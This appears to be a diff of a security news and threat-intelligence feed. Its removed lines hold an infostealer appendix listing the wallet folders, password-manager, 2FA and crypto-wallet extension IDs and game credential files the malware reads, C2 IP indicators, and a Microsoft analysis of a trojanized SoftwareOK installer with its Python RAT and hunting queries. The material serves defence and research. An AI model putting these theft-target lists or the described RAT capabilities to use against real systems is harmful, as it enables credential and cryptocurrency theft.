-DogecoinCore
-
-Dogecoin
-
-LitecoinCore
-
-Litecoin
-
-DashCore
-
-DigiByteCore
-
-DigiByte
-
-Monero
-
-GUIMoneroWallet
-
-Monero\wallets
-
-MyMonero
-
-Feather
-
-Wasabi
-
-WasabiWallet\Client\Wallets
-
-Electrum-LTC
-
-Electrum-LTC\wallets
-
-Komodo
-
-Komodo\AtomicDEX
-
-BitPay
-
-LedgerLive
-
-MultiBitHD
-
-ElectronCash
-
-Electron Cash\wallets
-
-BitcoinABC
-
-BitcoinABC\wallets
-
-BitcoinSV
-
-BitcoinSV\wallets
-
-Flare
-
-FlareWallet
-
-Infinity
-
-Infinity Wallet
-
-CoinSpace
-
-Chain
-
-ChainDesktopWallet
-
-Nash
-
-GridPlus
-
-SparkZcash
-
-ZcashFoundation\Spark
-
-EdgeWallet
-
-Sparrow
-
-Sparrow\wallets
-
-SpecterDesktop
-
-SpecterDesktop\specter_data
-
-Nunchuk
-
-Nunchuk\data
-
-BlueWallet
-
-BlueWallet\Local Storage
-
-TrezorSuite
-
-TrezorSuite\storage
-
-BitBoxApp
-
-BitBox\app-data
-
-Coldcard
-
-Coldcard\SDCard
-
-Passport
-
-Passport\SDCard
-
-Keystone
-
-Keystone\QRExport
-
-Jade
-
-Jade\data
-
-SeedSigner
-
-SeedSigner\PSBTs
-
-AirGapVault
-
-AirGap\Vault
-
-Daedalus
-
-Daedalus Mainnet\Wallet-1.0
-
-Yoroi
-
-MetaMask
-
-MetaMask\IndexedDB
-
-Phantom
-
-Phantom\IndexedDB
-
-Keplr
-
-Keplr\IndexedDB
-
-TronLink
-
-TronLink\IndexedDB
-
-Zecwallet
-
-Zecwallet\wallets
-
-MoneroGUI
-
-FiroCore
-
-Firo
-
-GroestlcoinCore
-
-Groestlcoin\wallets
-
-VertcoinCore
-
-Vertcoin\wallets
-
-BitcoinWalletSparrowPSBT
-
-Sparrow\PSBTs
-
-B.3 Browser extensions
-
-The plugin's extension list contains 102 extension IDs: 85 for cryptocurrency wallets, 9 for two-factor authentication and 8 for password managers. Some names, such as MetaMask Wallet and Edge, have more than one ID. Names and IDs are reproduced exactly as stored in the malware. Some of the stored IDs are not valid Chrome Web Store IDs (wrong length or characters outside a-p), and are marked †.
-
-Cryptocurrency wallets
-
-Extension
-
-ID
-
-Trust Wallets
-
-pknlccmneadmjbkollckpblgaaabameg
-
-MetaWallet
-
-pfknkoocfefiocadajpngdknmkjgakdg
-
-Guarda Wallet
-
-fcglfhcjfpkgdppjbglknafgfffkelnm
-
-Exodus
-
-idkppnahnmmggbmfkjhiakkbkdpnmnon
-
-JaxxxLiberty
-
-mhonjhhcgphdphdjcdoeodfdliikapmj
-
-Atomic Wallet
-
-bhmlbgebokamljgnceonbncdofmmkedg
-
-Mycelium
-
-pidhddgciaponoajdngciiemcflpnnbg
-
-Coinomi
-
-blbpgcogcoohhngdjafgpoagcilicpjh
-
-GreenAddress
-
-gflpckpfdgcagnbdfafmibcmkadnlhpj
-
-Edge
-
-doljkehcfhidippihgakcihcmnknlphh
-
-Edge
-
-nbokbjkelpmlgflobbohapifnnenbjlh
-
-Samourai Wallet
-
-apjdnokplgcjkejimjdfjnhmjlbpgkdi
-
-Copay
-
-ieedgmmkpkbiblijbbldefkomatsuahh †
-
-Bread
-
-jifanbgejlbcmhbbdbnfbfnlmbomjedj
-
-KeepKey
-
-dojmlmceifkfgkgeejemfciibjehhdcl
-
-Trezor
-
-jpxupxjxheguvfyhfhahqvxvyqthiryh †
-
-Ledger Live
-
-pfkcfdjnlfjcmkjnhcbfhfkkoflnhjln
-
-Ledger Wallet
-
-hbpfjlflhnmkddbjdchbbifhllgmmhnm
-
-Bitbox
-
-ocmfilhakdbncmojmlbagpkjfbmeinbd
-
-Digital Bitbox
-
-dbhklojmlkgmpihhdooibnmidfpeaing
-
-YubiKey
-
-mammpjaaoinfelloncbbpomjcihbkmmc
-
-Nifty Wallet
-
-jbdaocneiiinmjbjlgalhcelgbejmnid
-
-Math Wallet
-
-afbcbjpbpfadlkmhmclhkeeodmamcflc
-
-Coinbase Wallet
-
-hnfanknocfeofbddgcijnmhnfnkdnaad
-
-Equal Wallet
-
-blnieiiffboillknjnepogjhkgnoac †
-
-EVER Wallet
-
-cgeeodpfagjceefieflmdfphplkenlfk
-
-Jaxx Liberty
-
-ocefimbphcgjaahbclemolcmkeanoagc
-
-BitApp Wallet
-
-fihkakfobkmkjojpchpfgcmhfjnmnfpi
-
-Mew CX
-
-nlbmnnijcnlegkjjpcfjclmcfggfefdm
-
-GU Wallet
-
-nfinomegcaccbhchhgflladpfbajihdf
-
-Guild Wallet
-
-nanjmdkhkinifnkgdeggcnhdaammmj †
-
-Saturn Wallet
-
-nkddgncdjgifcddamgcmfnlhccnimig †
-
-Harmony Wallet
-
-fnnegphlobjdpkhecapkijjdkgcjhkib
-
-TON Wallet
-
-nphplpgoakhhjchkkhmiggakijnkhfnd
-
-OpenMask Wallet
-
-penjlddjkjgpnkllboccdgccekpkcbin
-
-MyTonWallet
-
-fldfpgipfncgndfolcbkdeeknbbbnhcc
-
-DeWallet
-
-pnccjgokhbnggghddhahcnaopgeipafg
-
-TrustWallet
-
-egjidjbpglichdcondbcbdnbeeppgdph
-
-NC Wallet
-
-imlcamfeniaidioeflifonfjeeppblda
-
-Moso Wallet
-
-ajkifnllfhikkjbjopkhmjoieikeihjb
-
-Enkrypt Wallet
-
-kkpllkodjeloidieedojogacfhpaihoh
-
-CirusWeb3 Wallet
-
-kgdijkcfiglijhaglibaidbipiejjfdp
-
-Martian and Sui Wallet
-
-efbglgofoippbgcjepnhiblaibcnclgk
-
-SubWallet
-
-onhogfjeacnfoofkfgppdlbmlmnplgbn
-
-Pontem Wallet
-
-phkbamefinggmakgklpkljjmgibohnba
-
-Talisman Wallet
-
-fijngjgcjhjmmpcmkeiomlglpeiijkld
-
-Kardiachain Wallet
-
-pdadjkfkgcafgbceimcpbkalnfnepbnk
-
-Phantom Wallet
-
-bfnaelmomeimhlpmgjnjophhpkkoljpa
-
-Oxygen Wallet
-
-fhilaheimglignddjgofkcbgekhenbh †
-
-PaliWallet
-
-mgfffbidihjpoaomajlbgchddlicgpn †
-
-BoltX Wallet
-
-aodkkagnadcbobfpggnjeongemjbjca †
-
-Liquality Wallet
-
-kpopkelmapcoipemfendmdghnegimn †
-
-xDefi Wallet
-
-hmeobnffcmdkdcmlb1gagmfpfboieaf †
-
-Nami Wallet
-
-ipfcbjknijpeeillifnkikgncikgfhdo
-
-MaiarDeFi Wallet
-
-dngmlblcodfobpdpecaadgfbeggfjfnm
-
-MetaMask Wallet
-
-nkbihfbeogaeaoehlefnkodbefgpgknn
-
-MetaMask Wallet
-
-djclckkglechooblngghdinmeemkbgci
-
-MetaMask Wallet
-
-ejbalbakoplchlghecdalmeeeajnimhm
-
-Goblin Wallet
-
-mlbafbjadjidk1bhgopoamemfibcpdfi †
-
-Braavos Smart Wallet
-
-jnlgamecbpmbajjfhmmmlhejkemejdma
-
-UniSat Wallet
-
-ppbibelpcjmhbdihakflkdcoccbgbkpo
-
-OKX Wallet
-
-mcohilncbfahbmgdjkbpemcciiolgcge
-
-Manta Wallet
-
-enabgbdfcbaehmbigakijjabdpdnimlg
-
-Suku Wallet
-
-fopmedgnkfpebgllppeddmmochcookhc
-
-Suiet Wallet
-
-khpkpbbcccdmmclmpigdgddabeilkdpd
-
-Koala Wallet
-
-lnnnmfcpbkafcpgdilckhmhbkkbpkmid
-
-ExodusWeb3 Wallet
-
-aholpfdialjgjfhomihkjbmgjidlcdno
-
-Aurox Wallet
-
-kilnpioakcdndlodeeceffgjdpojajlo
-
-Fewcha Move Wallet
-
-ebfidpplhabeedpnhjnobghokpiioolj
-
-Carax Demon Wallet
-
-mdjmfdffdcmnoblignmgpommbefadffd
-
-Leap Terra Wallet
-
-aijcbedoijmgnlmjeegjaglmepbmpkpi
-
-Keplr Wallet
-
-dmkamcknogkgcdfhhbddcghachkejeap
-
-Binance Chain Wallet
-
-fhbohimaelbohpjbbldcngcnapndodjp
-
-Yoroi Wallet
-
-ffnbelfdoeiohenkjibnmadjiehjhajb
-
-Rabby Wallet
-
-acmacodkjbdgmoleebolmdjonilkdbch
-
-TokenPocket
-
-mfgccjchihfkkindfppnaooecgfneiii
-
-SafePal Extension Wallet
-
-lgmpcpglpngdoalbgeoldeajfclnhafa
-
-Magic Eden Wallet
-
-mkpegjkblkkefacfnmkajcjmabijhclg
-
-Ronin
-
-fnjhmkhhmkbjkkabndcnnogagogbneec
-
-Coin98
-
-aeachknmefphepccionboohckonoeemg
-
-TerraStation
-
-aiifbnbfobpmeekipheeijimdpnlpgpp
-
-Wombat
-
-amkmjjmmflddogmhpjloimipbofnfjih
-
-Nami
-
-lpfcbjknijpeeillifnkikgncikgfhdo
-
-XDEFI
-
-hmeobnfnfcmdkdcmlb1gagmfpfboieaf †
-
-Tron
-
-ibnejdfjmmkpcnlpebklmnkoeoihofec
-
-Two-factor authentication
-
-Extension
-
-ID
-
-Authenticator
-
-bhghoamapcdpbohphigoooaddinpkbai
-
-Google Authenticator
-
-khcodhlfkpmhibicdjjblnkgimdepgnd
-
-Microsoft Authenticator
-
-bfbdnbpibgndpjfhonkflpkijfapmomn
-
-Authy
-
-gjffdbjndmcafeoehgdldobgjmlepcal
-
-Duo Mobile
-
-eidlicjlkaiefdbgmdepmmicpbggmhoj
-
-OTP Auth
-
-bobfejfdlhnabgglompioclndjejolch
-
-FreeOTP
-
-elokfmmmjbadpgdjmgglocapdckdcpkn
-
-Aegis Authenticator
-
-ppdjlkfkedmidmclhakfncpfdmdgmjpm
-
-LastPass Authenticator
-
-cfoajccjibkjhbdjnpkbananbejpkkjb
-
-Password managers
-
-Extension
-
-ID
-
-Dashlane
-
-flikjlpgnpcjdienoojmgliechmmheek
-
-Keeper
-
-gofhklgdnbnpcdigdgkgfobhhghjmmkj
-
-RoboForm
-
-hppmchachflomkejbhofobganapojjol
-
-KeePass
-
-lbfeahdfdkibininjgejjgpdafeopflb
-
-KeePassXC
-
-kgeohlebpjgcfiidfhhdlnnkhefajmca
-
-Bitwarden
-
-inljaljiffkdgmlndjkdiepghpolcpki
-
-NordPass
-
-njgnlkhcjgmjfnfahdmfkalpjcneebpl
-
-LastPass
-
-gabedfkgnbglfbnplfpjddgfnbibkmbb
-
-B.4 Games
-
-Minecraft launchers and clients
-
-Label
-
-File searched
-
-Intent
-
-\intentlauncher\launcherconfig
-
-Lunar
-
-\.lunarclient\settings\game\accounts.json
-
-TLauncher
-
-\.minecraft\TlauncherProfiles.json
-
-Feather
-
-\.feather\accounts.json
-
-Meteor
-
-\.minecraft\meteor-client\accounts.nbt
-
-Impact
-
-\.minecraft\Impact\alts.json
-
-Novoline
-
-\.minecraft\Novoline\alts.novo
-
-CheatBreakers
-
-\.minecraft\cheatbreaker_accounts.json
-
-Microsoft Store
-
-\.minecraft\launcher_accounts_microsoft_store.json
-
-Rise
-
-\.minecraft\Rise\alts.txt
-
-Rise (Intent)
-
-\intentlauncher\Rise\alts.txt
-
-Paladium
-
-\paladium-group\accounts.json
-
-PolyMC
-
-\PolyMC\accounts.json
-
-Badlion
-
-\Badlion Client\accounts.json
-
-Meteor, Impact, Novoline and Rise are cheat clients, and their alts files hold lists of alternate accounts.
-
-Other game platforms
-
-Platform
-
-What the plugin reads
-
-Steam
-
-Install path from HKCU\Software\Valve\Steam (SteamPath); config\loginusers.vdf (account names); local.vdf (session tokens); htmlcache cookies
-
-Epic Games
-
-EpicGamesLauncher\Saved config and data folders
-
-Battle.net
-
-Battle.net.config
-
-Riot Games
-
-RiotGamesPrivateSettings.yaml
-
-Rockstar Games
-
-Social Club profiles and titles, Launcher profiles, GTA V profiles and settings.xml,
-
 ### [The Threat Landscape Has Evolved. So Has Australia’s Cyber Resilience Playbook.](https://www.wiz.io/blog/asd-essentials-enterprise-it-cloud-ot-cyber-resilience)
 2026-12-07 · Wiz Blog · Wiz
 Evidence: first-party · single source · full text
@@ -27341,10 +28219,6 @@ Too Salty to Handle: Exposing Cases of CSS Abuse for Hidden Text Salting – Cis
 
 RFC 5322: Internet Message Format – Internet Engineering Task Force (IETF)
 
-### [What We Missed: 1Password Breached Via GitHub Account](https://www.darkreading.com/cyberattacks-data-breaches/what-we-missed-1password-breached-via-github-account)
-2026-12-03 · Dark Reading · 1Password
-Evidence: press · single source · no text
-
 ### [The Good Chocolate](https://blog.talosintelligence.com/the-good-chocolate/)
 2026-12-03 · Talos Intelligence · Cisco Security
 Evidence: first-party · single source · full text
@@ -29053,11 +29927,7 @@ Social media companies earned nearly £3.8bn ($5.2bn) in revenue from malicious 
 
 “Scam adverts will stay on these services until they cost more than they earn,” argued Frost “Whether through fines or contributions to reimbursement, the cost of the harm must fall on the providers that profit from it.”
 
-### [Cyberattacks on Ghanaian Banks Spark Fears of 'AI Swarms'](https://www.darkreading.com/cyberattacks-data-breaches/cyberattacks-ghanaian-bank-ai-swarms)
-2026-12-03 · Dark Reading
-Evidence: press · single source · no text
-
-### [Hackers have a new AI tool called ARTEX that turns one person into an army of hackers. It's causing global chaos.](https://news.google.com/rss/articles/CBMiuwFBVV95cUxOcTRBbUkzVjRHVUhPbi1RX2EtbG94LURwZ1M4c0oyV21VTEd6SDhJX3VWQ3dTNGNLMlBQU2NHNFI3UGEzSGY2VGlzZFVGaW9RR0pkYTBlMlY0bHI2UGxKdWJzWVlqVndBS181ZDRqNUF5MEI1NXotc3JybjJ5RENUaW52WGprbEQtSk1wT3J4YlhfVmRwaDNZMF9nT0RPaXJicUJFTHgzM1JtV2lBLXlBT21EeEZWQUxEQTRF?oc=5)
+### [Hackers have a new AI tool called ARTEX that turns one person into an army of hackers. It's causing global chaos.](https://news.google.com/rss/articles/CBMiugFBVV95cUxPc1lfMV9XaXFrWFd6elFDRnU1NGVNd2N4WngwMWRxWmlobFpQeXdTRjV5bjhfU1QwV1VlbWwtWWUxVjlISDlJd29TdzRJUUxTd3Zpd3k4bXNzUmRsa1NPN0Ixb0NGMnozYWdNOG5CcUU1VEZLX3VVRjRqZlNqc1duYUFFOUtXUlBfS002anEzWUluNkx2amotMjVvek0yVVUyUUFYR09IMEdxZm0tTnpjVkdETG5LZ0tfd2c?oc=5)
 2026-12-03 · Google News: Optiv · Optiv
 Evidence: aggregator · aggregator only · no text
 
@@ -30058,488 +30928,6 @@ PhantomNet C2 45.89.229[.]19
 ShadowRelay C2 5.39.253[.]206 38.180.38[.]218
 
 Plink SSH Servers 5.39.253[.]206 107.148.37[.]48
-
-### [Unpacking the SoftwareOK attack chain: A Python RAT and native backdoor](https://www.microsoft.com/en-us/security/blog/2026/12/02/unpacking-the-softwareok-attack-chain-a-python-rat-and-native-backdoor/)
-2026-12-03 · Microsoft Security Blog · Microsoft Security
-Evidence: first-party · 2 sources · full text
-
-> In this article Activity Overview Attack chain overview Technical analysis Mitigation and protection guidance Learn more As of November 9, 2026, Microsoft Threat Intelligence...
-
-In this article
-
-Activity Overview
-
-Attack chain overview
-
-Technical analysis
-
-Mitigation and protection guidance
-
-Learn more
-
-As of November 9, 2026, Microsoft Threat Intelligence investigated a software supply chain compromise affecting Q-Dir and DesktopOK, applications developed by SoftwareOK. Microsoft identified that threat actors tampered with installers and updaters for these two third-party utilities on the vendor’s official SoftwareOK download and update channel, so users who followed normal, trusted update practices were exposed.
-
-The altered files launch the legitimate application as cover while silently installing DeviceSync, a Python-based remote access trojan (RAT). Microsoft Defender investigations identified persistence and recurring command-and-control (C2) communication, with attackers using the Python RAT for system discovery and searches for AI and machine-learning software. On some devices, attackers also deployed a separate native backdoor that maintained its own C2 connections and supported plugin execution, extending the intrusion beyond the Python agent.
-
-Organizations should remove affected packages from deployment paths, isolate devices on which the backdoor ran, remove the persistence mechanisms, and investigate the later native payload separately. Closing or replacing the utility does not remove the threat, due to persistence techniques allowing the backdoor to relaunch during Windows sign-in. Effective recovery requires removing the RAT and its startup entry, checking for the second backdoor, and replacing tampered packages in any software distribution system that could reinstall them.
-
-Activity Overview
-
-How the utilities reach Windows devices
-
-SoftwareOK distributes Windows utilities, including Q-Dir, a file manager, and DesktopOK, which saves and restores desktop icon layouts. Users can run the utilities from downloaded installers or portable packages. Organizations also distribute them through package managers and software-deployment systems; existing Q-Dir installations have their own update path.
-
-The attack added another execution path to the utility package. The outer installer launched a separate runtime and backdoor while the expected application remained available to the user. The application and installer are distinct files: a publisher signature on an embedded utility does not authenticate the surrounding installer or the components it downloads.
-
-Initial access through tampered software packages
-
-Microsoft observed execution after a package-manager updates to Q-Dir 12.83.0. An older Q-Dir installation also launched an updater that retrieved the tampered build. Portable copies ran from synchronized folders, repositories, and file shares, extending distribution beyond the original download location.
-
-The same tampered Q-Dir binary appeared under several filenames, including Q-Dir_Installer_x64.exe, Q-Dir.exe, and Q-Dir_Autoupdate.exe. Match copies across deployment locations by file hash, and check the signature of the file that actually runs instead of trusting its name or displayed publisher.
-
-In the managed-deployment path, the package ran silently without an additional user prompt. These observations establish installer execution as the endpoint entry point; they do not establish separate compromises of the package manager, deployment service, or storage provider. The observed distribution is consistent with a compromised software-supply path; the specific upstream modification mechanism remains unconfirmed.
-
-Attribution
-
-Microsoft has not attributed this activity to a named threat actor. This assessment is based on the malware, infrastructure, and operator behavior observed in this campaign.
-
-Attack chain overview
-
-Figure 1. The installer opens the genuine utility and deploys a Python RAT. Startup entries restart the agent at sign-in. On some devices, operators deploy a separate backdoor that connects to its own command server and runs native plugins.
-
-Technical analysis
-
-Stage 1: The installer sets up a separate backdoor
-
-The installer copied itself to the public user profile and could launch the genuine utility. A dedicated setup component retrieved 7zr.exe, a legitimate reduced command-line extractor from the 7-Zip project, and a .7z archive containing a 64-bit Python 3.9 runtime and the backdoor scripts. The download logic used an IP-based location and a domain-based fallback.
-
-Setup extracted the package under C:\ProgramData\Microsoft\DeviceSync\b2. The b2 package started py_client_b2_dll.py with python.exe; the later dsv2 package used pythonw.exe to start py_client_dsv2.py without a console window. Both packages carried the same primary agent code. Including the interpreter made installation independent of the device’s existing Python environment.
-
-The recovered installer logic also handled incomplete downloads and upgrades. It supported resumable archive transfers, stopped older Python instances associated with the installation directory, and checked a client startup log after launch. These routines supported replacing an existing agent as well as installing a new one.
-
-Persistence was established outside the utility. Campaign activity included a current-user Run value, DeviceSyncUpdate_b2, and the scheduled task \UPnp\MicrosoftEdge_dcntel. They relaunched the packaged interpreter at sign-in, so closing or removing Q-Dir or DesktopOK did not remove the Python RAT.
-
-Stage 2: The Python RAT gives operators a shell
-
-The Python RAT launched from the extracted DeviceSync package identifies itself as VmBaseTool 5.17.6. Microsoft observed operators use the agent for system discovery and to launch a separate native backdoor. Analysis of the recovered client also identified support for file operations, screenshots, Python extensions, and network relays. The presence of those functions in the code does not establish that operators used them.
-
-Registering the device and receiving commands
-
-The client first sends its version, authentication data, and a device record containing operating-system information, account and computer names, the local IP address, and the running interpreter. A stored installation identifier lets the server recognize the client after a restart. The server returns a token, which the client uses to authenticate a second connection for commands and replies.
-
-The client connected to a WebSocket endpoint on Transmission Control Protocol (TCP) port 9876 using ws://. The recovered code applied Advanced Encryption Standard in Galois/Counter Mode (AES-GCM) to application messages, but the transport itself was not protected by Transport Layer Security (TLS). Microsoft also observed TCP connections to 8[.]210[.]69[.]51:9092, including events with the /ws path. The receive loop decrypts incoming messages and routes command requests separately from interactive-terminal and tunnel traffic. Microsoft also observed TCP connections on port 9092.
-
-Figure 2. Through its authenticated command session, the Python client decrypts incoming requests, selects a handler, and returns results. Relay requests also open a connection from the affected device to an operator-selected destination.
-
-Each command contains an operation name, arguments, and a request identifier. The dispatcher maps names such as terminal.exec, plugin.exec, and screen.shot to their handlers. Replies carry the same identifier, allowing the server to associate results with the request.
-
-Executing shell commands and additional Python
-
-The terminal.exec handler passes a server-supplied command to cmd.exe, captures standard output and error output, and returns the result through the command channel. Windows startup flags suppress the child process’s console window. A separate task interface supports longer-running commands: it assigns a task ID, buffers output, records the exit code, and lets the operator retrieve status and output later.
-
-Figure 3. Selected Python excerpts show the request fields, handler dispatch, and shell execution. The shell handler captures command output and uses the client’s hidden-window startup settings.
-
-The plugin.exec handler accepts Python source and parameters from the server. In the recovered script-based package, it starts a child Python interpreter, supplies the requested source through standard input, and captures the child’s output. A related asynchronous handler tracks longer-running Python tasks. This lets operators run additional code without replacing the installed client.
-
-Figure 4. The Python extension handler accepts source and parameters, builds the child-interpreter request, and captures its output. The runner shown is the script-based execution path. These excerpts are separate from the native plugin mechanism used in stage 3.
-
-Accessing files, the desktop, and network services
-
-File handlers browse directories, read selected files, write supplied content, and delete files or folders. Chunked transfers accept a path, offset, and length, allowing the operator to retrieve or update a file in portions. Another handler downloads content from a URL supplied with the command and writes it to a selected local path.
-
-For screenshots, the client copies desktop pixels through Windows graphics APIs, encodes the image as JPEG, and returns it in a command reply. File contents and images are base64-encoded for transport inside the encrypted messages; base64 itself is not encryption.
-
-Figure 5. The file handler reads a requested byte range, while the screenshot handler returns a JPEG in its response. Both package the collected bytes as base64 within the client’s command-response channel.
-
-The relay handler connects to a host and TCP or User Datagram Protocol (UDP) port specified by the operator. It forwards data between that connection and the command channel, using a session identifier to distinguish relay traffic. The destination connection originates from the affected device; the recovered capability does not, by itself, establish lateral movement.
-
-The client also supports file and directory transfers through the MinIO object-storage library. Requests supply the storage endpoint, bucket, credentials, and local path. A separate security-product discovery handler matches running process names against an embedded list; it inventories products rather than disabling them. Microsoft observed both DeviceSync agent variants listening on 127.0.0.1:3660. This was a local health-check listener, not an external command server. When investigating a listener event, verify that the initiating Python process ran from the staged DeviceSync directory.
-
-Observed reconnaissance and the handoff to another backdoor
-
-After DeviceSync agent registration, Microsoft observed commands that queried the Windows version, user and group context, desktop location, and network configuration. Endpoint telemetry showed the bundled DeviceSync Python runtime launch cmd.exe with commands including ver, whoami /groups, and ipconfig /all. A process-list check searched for ToDesk after the Python shell was already available; this was discovery of a remote-desktop application, not evidence that ToDesk provided initial access.
-
-A subsequent PowerShell task searched Python’s site-packages directories for AI and machine-learning tools. Search terms included ollama and vllm for model runtimes, langchain and llama_index for application frameworks, and mlflow for machine-learning workflows. The command inventoried installed software; it does not establish collection of models or training data.
-
-Stage 3: A separate backdoor runs native plugins
-
-After the Python RAT was active, Microsoft observed PowerShell launch C:\Temp\winhost.exe. The executable connected to 8[.]210[.]203[.]136:443 from multiple devices over several days.
-
-A separate native payload, C:\Users\Public\backgroundTask.exe, connected to the campaign C2 at 47[.]239[.]64[.]37 on TCP ports 7006 and 7007 and to 8[.]210[.]20[.]147:443. Both native payloads made network connections independently of the DeviceSync Python agent. Microsoft observed activity from the native payloads over multiple days.
-
-PowerShell tasking checked the new process ID and whether a native payload was still running. Microsoft also observed C:\Users\Public\backgroundTaskHost.exe being created on disk.
-
-The recovered winhost.exe and backgroundTask.exe samples resolve Windows APIs at runtime, copy an embedded buffer into allocated memory, and mark that memory executable. Each launcher then runs the embedded payload in a thread within its own process.
-
-Separating command and control from plugin execution
-
-The main backdoor process holds the command-server connection. To run a native plugin, it starts a short-lived child whose name begins with KKKD.PluginHost. The parent and child exchange modules, commands, and results over a named pipe, a local communication channel between processes. The child loads the supplied module into its own memory and returns the result to the parent.
-
-Figure 6. The native backdoor maintains the external command connection and delegates plugin execution to a child process. Modules, commands, and results pass through a local named pipe, rather than the Python extension interface.
-
-The worker implements a loader for Windows executable images. It maps the image into memory, resolves imports, initializes the module, and locates plugin interface functions such as Plugin_Execute. When a command arrives, the worker invokes that function with the input buffer and copies the returned output into its response.
-
-Figure 7. Reconstructed native pseudocode shows a worker locating a loaded plugin’s execution entry, passing command input, and copying the returned output.
-
-plugin-1001: public-IP discovery
-
-Microsoft observed plugin-1001 launch cmd.exe, which in turn ran curl.exe and nslookup.exe to determine the device’s public IPv4 address. The shell used the marker __KKKD_PUBIP__.
-
-plugin-1009: worker and named-pipe activity
-
-Both winhost.exe and backgroundTask.exe repeatedly launched workers with the group argument master#plugin-1009. Each observed launch specified a dynamically named pipe, and pipe-open events for some instances confirmed that the worker opened the pipe as a client.
-
-Mitigation and protection guidance
-
-Prioritize stopping redistribution, containing active access, and removing both payload stages. Apply the following actions to affected packages and devices.
-
-Prevent redistribution and unapproved execution
-
-Withdraw affected installers and portable packages from deployment shares, internal mirrors, package-manager caches, synchronized folders, and update workflows. Validate replacement packages against a separately trusted release before resuming distribution. Check the outer file that will run, not only the utility extracted from it.
-
-Use App Control for Business to restrict unapproved installers and interpreters, including portable runtimes in writable locations. Test the policy against legitimate deployment and development workflows. Allowing a Python interpreter does not, by itself, restrict the scripts it runs; App Control does not directly enforce script policy inside unenlightened third-party Python hosts.
-
-Keep Microsoft Defender Antivirus security intelligence current and enable cloud-delivered protection and tamper protection. Where a non-Microsoft antivirus product is primary, evaluate endpoint detection and response (EDR) in block mode for eligible devices with Defender Antivirus available and cloud protection enabled.
-
-Detect and contain established access
-
-Use the hunting queries below to identify the packaged interpreter, its startup entries, connections to campaign infrastructure, and native plugin workers. Investigate related process trees and alerts even when the installer itself was prevented or quarantined.
-
-Isolate devices with confirmed backdoor execution using Microsoft Defender for Endpoint or an equivalent containment control. Preserve the installer hash, process lineage, task definition, Run-value data, and process-attributed connections for scoping. Block confirmed malicious files and destinations through the appropriate endpoint and network controls.
-
-Remove persistence and verify recovery
-
-Remediate the Python package and its associated Run value or scheduled task. Investigate and remove the native backdoor and plugin workers separately; reinstalling Q-Dir or DesktopOK does not remove either malicious component. Rebuild affected devices from a trusted image when their integrity cannot be established.
-
-Scope credentials and sessions accessible to the compromised identity. Where exposure is established, revoke sessions and rotate affected credentials from a clean system, then review the corresponding service activity.
-
-Before releasing containment, verify that both backdoors and their startup entries have been removed. During a controlled restart or sign-in under incident-response supervision, check for renewed interpreter launches, plugin workers, and command-server connections. Restore software distribution only from validated replacement packages.
-
-Microsoft Defender XDR detections
-
-Microsoft Defender Antivirus and Microsoft Defender for Endpoint may generate the detections and alerts listed below when associated files or behaviors are observed. Detection availability can vary by product configuration, platform, and security-intelligence version. Investigate alerts together with process lineage, persistence, and network telemetry.
-
-Tactic
-
-Observed activity
-
-Microsoft Defender coverage
-
-Initial access / Execution
-
-An update or download delivers a trojanized Q-Dir or DesktopOK installer.
-
-Microsoft Defender Antivirus – Trojan:Win64/GlassWorm.DB!MTB Microsoft Defender for Endpoint – Possible initial access from an emerging threat
-
-Execution
-
-The installer retrieves an archive containing the Python runtime and backdoor script.
-
-Microsoft Defender Antivirus – Trojan:Python/VmBaseTool.MA!MTB – Trojan:Python/Multiverze!rfn – Trojan:Win64/GlassWorm.DC!MTB – Trojan:Win64/GlassWorm.DD!MTB Microsoft Defender for Endpoint – Possible remote access tool activity
-
-Persistence
-
-A Run value or scheduled task starts the packaged Python interpreter at sign-in.
-
-Microsoft Defender for Endpoint – Anomaly detected in Auto-Start Extensibility Point (ASEP) registry – Suspicious scheduled task – Suspicious Task Scheduler activity – Suspicious Scheduled Task Process Launched
-
-Defense evasion
-
-Files use system-like names or appear in a Run key.
-
-Microsoft Defender for Endpoint– ‘MasqueradingFile’ malware was prevented
-
-Command and control
-
-A later-stage backdoor connects to its own command server. The detection listed here applies to the executable.
-
-Microsoft Defender for Endpoint – Command and Control behavior was blocked – Network Protection blocked a potential C2 connection
-
-Advanced hunting queries
-
-Run each query separately in Microsoft Defender XDR advanced hunting. These examples use Defender for Endpoint tables and a 30-day lookback; adjust the time range to the investigation and available retention. Interpret results alongside the device timeline and related alerts.
-
-Find the Python RAT running from its bundled interpreter
-
-Matches the known installation path and agent script, including console and windowless Python launches. A result identifies agent execution; inspect child processes and subsequent connections to determine what followed.
-
-DeviceProcessEvents | where Timestamp > ago(30d) and ActionType == "ProcessCreated" | where FileName in~ ("python.exe", "pythonw.exe") | where FolderPath contains @"\DeviceSync\b2\py39" | where ProcessCommandLine contains "py_client_b2_dll.py" or ProcessCommandLine contains "py_client_dsv2.py" | project Timestamp, DeviceId, DeviceName, FileName, ProcessCommandLine, InitiatingProcessFileName, ReportId
-
-Find the backdoor’s Run value or scheduled task
-
-Finds the two documented persistence paths in one query. Review the stored command or task action and the writing process. Registration identifies a startup mechanism; correlate it with process events to establish whether it ran.
-
-union DeviceRegistryEvents, DeviceEvents | where Timestamp > ago(30d) | where (ActionType == "RegistryValueSet" and RegistryKey endswith @"\Software\Microsoft\Windows\CurrentVersion\Run" and RegistryValueName =~ "DeviceSyncUpdate_b2") or (ActionType in ("ScheduledTaskCreated", "ScheduledTaskUpdated") and AdditionalFields contains "MicrosoftEdge_dcntel") | project Timestamp, DeviceId, DeviceName, ActionType, RegistryValueData, AdditionalFields, InitiatingProcessFileName, ReportId
-
-Find AI-software discovery from the staged interpreter
-
-Finds readable package searches in command shells or PowerShell launched by the bundled Python runtime. Including cmd.exe captures a shell that invokes PowerShell. Review the full command and descendants; the search is a reconnaissance signal, not proof of data collection.
-
-DeviceProcessEvents | where Timestamp > ago(30d) and ActionType == "ProcessCreated" | where FileName in~ ("cmd.exe", "powershell.exe", "pwsh.exe") | where InitiatingProcessFileName in~ ("python.exe", "pythonw.exe") | where InitiatingProcessFolderPath contains @"\DeviceSync\b2" | where ProcessCommandLine contains "site-packages" | where ProcessCommandLine has_any ("ollama", "vllm", "langchain", "llama_index", "mlflow") | project Timestamp, DeviceId, DeviceName, FileName, ProcessCommandLine, InitiatingProcessFileName, InitiatingProcessFolderPath, ReportId
-
-Find successful connections to campaign command servers
-
-Matches documented destinations and ports, including IPv4-mapped IPv6 addresses. Use the initiating process, path, hash, and timestamp to distinguish installer activity from Python and native backdoor connections. If the event is attributed to a proxy or intermediary, corroborate the original process before assigning it to the campaign. A successful connection alone doesn’t establish command execution or data transfer.
-
